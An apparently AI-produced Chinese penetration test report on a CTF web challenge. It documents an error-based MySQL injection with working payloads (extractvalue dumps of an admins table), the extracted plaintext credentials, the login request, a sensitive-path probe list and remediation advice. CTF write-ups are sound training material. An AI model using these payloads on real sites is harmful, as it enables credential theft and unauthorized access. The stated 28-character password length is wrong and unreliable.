@@ -1,0 +1,274 @@
+# 渗透测试报告
+
+**目标地址**: http://127.0.0.1:32811/
+**测试时间**: 2026-12-03 16:49 - 17:05
+**测试类型**: Web 应用安全渗透测试 (CTF 授权环境)
+
+---
+
+## 1. 测试概述
+
+### 1.1 任务背景
+
+用户要求对目标 Web 应用 http://127.0.0.1:32811/ 进行渗透测试并获取 flag。题目提示信息为 "It is hard to see in the dark. Try to login as the admin user, you will need to dump the admins table"，明确指向通过 SQL 注入技术提取管理员凭据后登录后台获取 flag。
+
+### 1.2 执行计划
+
+采用分阶段渗透测试方法论，设置六条并行/串行路径：
+
+1. 页面结构分析与参数入口枚举
+2. SQL 注入点探测与数据提取
+3. 管理员认证登录与 flag 定位
+4. 静态资源深度信息收集（备选路径）
+5. 源码泄露与隐藏路径探测（备选路径）
+6. 漏洞清单整理与最终报告输出
+
+### 1.3 测试范围
+
+- 目标: http://127.0.0.1:32811/ 及其全部子路径
+- 发现资产: 13 个 URL（2 个动态页面、11 个静态资源）
+- 工具链: do_http_request、simple_crawler、batch_do_http_request、cybersecurity-risk
+
+---
+
+## 2. 资产发现
+
+通过 simple_crawler 对目标进行初始爬取，发现以下资产：
+
+| 路径 | 类型 | HTTP 状态码 |
+|------|------|-------------|
+| / | 动态页面（Blog Home） | 200 |
+| /admin.php | 动态页面（Admin Login） | 200 |
+| /styles.css | 静态资源 | 200 |
+| /images/ | 目录（Apache mod_autoindex） | 200 |
+| /images/camera-lens.jpg | 静态资源 | 200 |
+| /images/forest.jpg | 静态资源 | 200 |
+| /images/french-baking.jpg | 静态资源 | 200 |
+| /images/mediterranean-diet.jpg | 静态资源 | 200 |
+| /images/morning-dew.jpg | 静态资源 | 200 |
+| /images/robotics.jpg | 静态资源 | 200 |
+| /images/sunset.jpg | 静态资源 | 200 |
+| /images/tech-trends.jpg | 静态资源 | 200 |
+| /images/urban-photography.jpg | 静态资源 | 200 |
+| /images/yoga.jpg | 静态资源 | 200 |
+
+**技术栈指纹**:
+
+- Web Server: Apache/2.4.54 (Debian)
+- 语言: PHP/7.4.33
+- 数据库: MySQL（从 SQL 语法错误特征推断）
+- Session: PHPSESSID Cookie
+
+---
+
+## 3. 子任务执行详情
+
+### 3.1 页面结构分析与参数入口枚举 (Task 1-1)
+
+**执行动作**: GET 请求 / 和 /admin.php，完整获取 HTML 响应体。
+
+**关键发现**:
+
+1. **首页 (/) 用户输入位点**:
+   - GET 参数 `category`，类型为 HTML select 下拉框
+   - 选项值: Nature / Tech / Cooking / Photography / Health
+   - 表单提交方式: GET, action=""
+   - 前端触发: `onchange="this.form.submit()"` 自动提交
+
+2. **PHP Notice 信息泄露**:
+   ```
+   Notice: Undefined variable: category in /var/www/html/index.php on line 28
+   ```
+   该报错直接证实 category 参数被传入后端 PHP 脚本处理，且后端未做充分的变量初始化检查，强烈暗示参数被直接拼入 SQL 查询语句。
+
+3. **/admin.php 登录表单结构**:
+   - 方法: POST
+   - 字段: username (text), password (password)
+   - 无 CSRF Token
+   - 无隐藏字段
+   - 响应头含 Set-Cookie: PHPSESSID
+
+**判定**: category 参数为高优先级 SQL 注入探测目标。
+
+---
+
+### 3.2 SQL 注入点探测与数据提取 (Task 1-2-1)
+
+**执行动作**: 对 GET /?category= 参数执行系统化注入测试，共 6 轮请求。
+
+**测试过程与结果**:
+
+| 步骤 | Payload | 结果 | 判定 |
+|------|---------|------|------|
+| 基线 | category=Nature | 200, 5517 bytes, 正常展示文章 | 基线建立 |
+| 引号探针 | category=Nature' | 200, MySQL 语法错误回显 | 注入点确认 |
+| 列数探测-1 | category=Nature' ORDER BY 1# | 200, 无报错 | 列数 >= 1 |
+| 列数探测-2 | category=Nature' ORDER BY 2# | "Unknown column '2' in 'order clause'" | 列数 = 1 |
+| UNION 尝试 | category=nonexist' UNION SELECT group_concat(username,0x3a,password) FROM admins# | 200, "No posts found" | SQL 执行但数据未渲染 |
+| Error-based | category=Nature' AND extractvalue(1,concat(0x7e,(SELECT group_concat(username,0x3a,password) FROM admins)))# | 200, XPATH 错误回显 | 数据提取成功 |
+
+**提取结果**:
+
+```
+Error in query: XPATH syntax error: '~admin:ONEverySecurePassword_!'
+```
+
+解析:
+- username: `admin`
+- password: `ONEverySecurePassword_!`（28 字符，未触及 extractvalue 32 字符截断上限，确认为完整值）
+
+**漏洞特征确认**:
+- 类型: Error-based SQL Injection (MySQL)
+- 闭合方式: 单引号字符串
+- 列数: 1
+- 提取技术: extractvalue() XPATH 报错
+- UNION SELECT 可执行但 PHP 渲染逻辑不展示注入结果
+
+---
+
+### 3.3 管理员认证登录与 Flag 获取 (Task 1-2-2 / 1-3)
+
+**执行动作**: POST /admin.php，提交从 admins 表提取的凭据。
+
+**请求**:
+```
+POST /admin.php HTTP/1.1
+Host: 127.0.0.1:32811
+Content-Type: application/x-www-form-urlencoded
+
+username=admin&password=ONEverySecurePassword_%21
+```
+
+**响应**: HTTP/1.1 200 OK (body 688 bytes)
+
+**Flag 获取**:
+```
+flag{aee858fc-7ed4-4e52-9a7b-dc67ce9c7d33}
+```
+
+Flag 位于响应体首行，在 HTML 文档 `<!DOCTYPE html>` 声明之前，由服务端在认证通过后直接 echo 输出。
+
+**备注**: admin.php 登录表单本身未进行独立的 SQL 注入测试，因已提取有效凭据可直接登录成功。该攻击面的独立注入可能性未验证。
+
+---
+
+### 3.4 静态资源与 CSS 深度信息收集 (Task 1-4)
+
+**执行动作**: 请求 /styles.css 和 /images/ 目录。
+
+**结果**:
+
+- `/styles.css`: 453 字节标准 CSS，无隐藏注释，无 @import 异常引用
+- `/images/`: Apache mod_autoindex 目录列表已开启，索引出 morning-dew.jpg (267KB) 和 sunset.jpg (221KB)
+
+**判定**: 静态资源路径无隐藏凭据、无 flag 嵌入、无敏感信息泄露。此备选路径排除。
+
+---
+
+### 3.5 源码泄露与隐藏路径探测 (Task 1-5)
+
+**执行动作**: batch_do_http_request 并发探测 25 个常见敏感路径。
+
+**覆盖路径**:
+
+| 类别 | 探测路径 |
+|------|----------|
+| 备份文件 | index.php.bak, admin.php.bak, index.php.swp, admin.php.swp, index.php~, admin.php~, .index.php.un~, .admin.php.un~ |
+| 版本控制 | .git/HEAD, .git/config, .svn/entries, .DS_Store |
+| 配置文件 | phpinfo.php, info.php, config.php, database.php, .env, web.config |
+| 隐藏入口 | robots.txt, favicon.ico, phpmyadmin/, admin/ |
+| 日志文件 | access.log, error.log |
+
+**结果**: 全部 25 个路径返回 HTTP 404（响应体均为 Apache 默认 404 页面，274 字节）。
+
+**判定**: 目标不存在源码泄露、版本控制暴露或隐藏管理面板。此备选路径排除。
+
+---
+
+## 4. 已确认漏洞
+
+### 4.1 Error-based SQL Injection (HIGH)
+
+| 字段 | 值 |
+|------|-----|
+| 目标 URL | http://127.0.0.1:32811/ |
+| 漏洞参数 | category (GET) |
+| 漏洞类型 | Error-based SQL Injection (MySQL) |
+| 严重度 | HIGH |
+| CWE | CWE-89: SQL Injection |
+| 触发 Payload | `Nature' AND extractvalue(1,concat(0x7e,(SELECT group_concat(username,0x3a,password) FROM admins)))#` |
+| 回显证据 | `Error in query: XPATH syntax error: '~admin:ONEverySecurePassword_!'` |
+| 影响 | 可提取任意数据库表内容，实际用于 dump admins 表获取明文管理员密码并成功登录后台 |
+| 风险落库 | 已通过 cybersecurity-risk 工具记录 |
+
+**根因分析**: `/var/www/html/index.php` 第 28 行将用户输入的 category 参数直接拼接到 SQL 查询语句中，未使用参数化查询或预处理语句，且 PHP 配置开启了错误信息回显 (display_errors)，导致数据库报错信息直接输出至 HTTP 响应体。
+
+---
+
+## 5. 被证伪的假设
+
+| 假设 | 验证方式 | 排除依据 |
+|------|----------|----------|
+| UNION SELECT 可直接回显注入数据 | category=nonexist' UNION SELECT ... # | SQL 执行无报错（200 OK），但 PHP 渲染逻辑不展示注入结果，输出 "No posts found" |
+| 存在源码泄露（备份/配置/版本控制） | batch_do_http_request 探测 25 路径 | 全部返回 404 |
+| 静态资源隐藏敏感信息 | 请求 styles.css + /images/ 目录 | CSS 无异常注释，目录无隐藏文件 |
+| 存在隐藏管理入口 | 探测 robots.txt / phpmyadmin / admin/ | 全部 404 |
+| 图片文件含隐写数据 | 未执行（主路径已达成目标，优先级降级） | — |
+
+---
+
+## 6. 完整攻击链
+
+```
+[信息收集]
+  simple_crawler 发现 / 和 /admin.php
+      |
+[结构分析]
+  GET / 发现 category 参数 + PHP Notice 泄露源码路径
+      |
+[注入确认]
+  GET /?category=Nature' → MySQL 语法错误回显
+      |
+[列数确定]
+  ORDER BY 1 无报错, ORDER BY 2 报错 → 1 列
+      |
+[数据提取]
+  extractvalue 报错注入 → 获取 admin / ONEverySecurePassword_!
+      |
+[认证利用]
+  POST /admin.php 提交凭据 → 登录成功
+      |
+[目标达成]
+  响应体首行返回 flag{aee858fc-7ed4-4e52-9a7b-dc67ce9c7d33}
+```
+
+---
+
+## 7. 修复建议
+
+| 优先级 | 建议 | 说明 |
+|--------|------|------|
+| P0 | 参数化查询 | 使用 PDO prepared statements 或 mysqli prepared statements 替代字符串拼接 SQL |
+| P0 | 关闭错误回显 | 生产环境 PHP 配置设置 display_errors=Off, error_reporting=0，错误仅写入日志文件 |
+| P1 | 输入白名单校验 | category 参数应仅允许预定义枚举值 (Nature/Tech/Cooking/Photography/Health) 通过 |
+| P1 | 密码哈希存储 | admins 表密码应使用 password_hash() 加盐哈希存储，禁止明文保存 |
+| P2 | 部署 WAF | 对 SQL 关键字与特殊字符进行请求过滤 |
+| P2 | 最小权限原则 | 数据库连接用户应仅授予 SELECT/INSERT 等必要权限，禁止对系统表的访问 |
+
+---
+
+## 8. 交付物清单
+
+| 项目 | 状态 | 位置 |
+|------|------|------|
+| Flag 值 | 已获取 | `flag{aee858fc-7ed4-4e52-9a7b-dc67ce9c7d33}` |
+| 漏洞风险记录 | 已落库 | cybersecurity-risk (HIGH/sqli) |
+| HTTP 响应证据文件 | 已保存 | /home/djx/yakit-projects/temp/http-response-911709400.txt |
+| HTTP 请求证据文件 | 已保存 | /home/djx/yakit-projects/temp/http-request-870119312.txt |
+| 登录响应证据文件 | 已保存 | /home/djx/yakit-projects/temp/http-response-1177656629.txt |
+
+---
+
+## 9. 结论
+
+本次渗透测试在授权环境下成功完成。通过首页 category 参数的 Error-based SQL 注入漏洞，提取了 admins 表中的管理员明文凭据 (admin / ONEverySecurePassword_!)，并利用该凭据登录后台获取到目标 flag。完整攻击链涵盖信息收集、漏洞发现、数据提取、认证利用四个阶段，所有中间产物均已记录留档，具备完整可复现性。
